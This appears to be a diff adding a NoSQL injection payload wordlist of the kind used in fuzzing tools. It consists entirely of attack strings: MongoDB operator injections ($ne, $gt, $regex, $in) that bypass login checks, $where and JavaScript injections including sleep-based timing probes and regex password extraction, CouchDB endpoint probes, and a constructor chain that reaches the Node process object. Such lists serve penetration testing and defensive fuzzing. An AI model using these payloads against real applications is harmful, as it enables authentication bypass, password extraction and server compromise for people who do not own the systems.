@@ -1,0 +1,94 @@
+'
+"
+\
+;
+{
+}
+'"`{ ;$Foo} $Foo \xYZ
+'||'1'=='1
+'||1==1//
+'||1==1%00
+' || '1'=='1
+'&&'1'=='2
+'&& this.password.match(/.*/)//
+'&& this.password.match(/.*/)%00
+'&& this.password.match(/^a.*$/)%00
+' && 0 && 'x
+' && 1 && 'x
+'%20%26%26%20this.password.match(/.*/)//+%00
+';return true;var x='
+';return 'a'=='a' && ''=='
+";return 'a'=='a' && ''=="
+0;return true
+true, $where: '1 == 1'
+, $where: '1 == 1'
+$where: '1 == 1'
+', $where: '1 == 1
+1, $where: '1 == 1'
+'; sleep(5000); var x='
+';sleep(5000);'
+1;sleep(5000)
+'; var d=new Date(); do{var cd=new Date();}while(cd-d<5000); var x='
+[$ne]=1
+[$ne]=
+[$gt]=
+[$gte]=
+[$lt]=~
+[$exists]=true
+[$regex]=.*
+[$regex]=^a
+[$regex]=.{1}
+[$regex]=.{8,}
+[$in][]=admin
+[$nin][]=admin
+[$where]=1
+[$where]=sleep(5000)
+[$eq]=admin
+[$not][$eq]=x
+[$type]=2
+username[$ne]=x&password[$ne]=x
+username[$regex]=.*&password[$regex]=.*
+username[$exists]=true&password[$exists]=true
+username=admin&password[$ne]=x
+username=admin&password[$gt]=
+username=admin&password[$regex]=^a
+login[$gt]=admin&login[$lt]=test&pass[$ne]=1
+{"$ne":null}
+{"$ne":""}
+{"$ne":1}
+{"$gt":""}
+{"$gt":-1}
+{"$exists":true}
+{"$regex":".*"}
+{"$regex":"^a"}
+{"$in":["admin","root","administrator"]}
+{"$nin":[""]}
+{"$where":"1==1"}
+{"$where":"sleep(5000)||true"}
+{"$expr":{"$eq":[1,1]}}
+{"$not":{"$eq":""}}
+{"username":{"$ne":null},"password":{"$ne":null}}
+{"username":"admin","password":{"$ne":""}}
+{"username":"admin","password":{"$gt":""}}
+{"username":{"$regex":".*"},"password":{"$regex":".*"}}
+{"username":{"$in":["admin","root"]},"password":{"$gt":""}}
+{"username":"admin","password":{"$regex":"^a"}}
+{"$where":"this.username=='admin' && this.password.match(/^a/)"}
+{"$or":[{},{"a":"a"}]}
+{"$and":[{},{}]}
+{"$func":"var_dump"}
+true
+false
+null
+[]
+{}
+{"$jsonSchema":{}}
+[{"$match":{}}]
+[{"$lookup":{"from":"users","as":"x","pipeline":[]}}]
+_all_docs
+_design
+_find
+{"selector":{"_id":{"$gt":null}}}
+db.version()
+;db.version();
+this.constructor.constructor('return process')()
